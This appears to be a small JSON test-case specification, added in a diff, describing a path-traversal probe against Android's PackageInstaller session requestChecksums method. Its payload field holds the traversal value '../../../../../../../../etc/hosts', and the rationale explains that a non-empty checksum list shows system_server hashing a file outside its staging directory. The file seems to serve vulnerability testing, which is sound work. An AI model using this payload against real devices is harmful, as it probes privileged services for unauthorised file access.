@@ -1,0 +1,17 @@
+{
+  "sink": {
+    "type": "SystemService",
+    "service_class": "android.content.pm.PackageInstaller",
+    "method": "requestChecksums"
+  },
+  "payload": {
+    "param_name": "name",
+    "value": "../../../../../../../../etc/hosts"
+  },
+  "evidence": {
+    "type": "checksum_returned",
+    "assertion": "outcome.returnedList != null && outcome.returnedList!!.isNotEmpty()"
+  },
+  "target_method": "PackageInstallerSession.requestChecksums",
+  "rationale": "F1: caller-supplied name passed to new File(stageDir, name) under cleared identity. Non-empty checksum list = system_server hashed an out-of-stageDir file."
+}
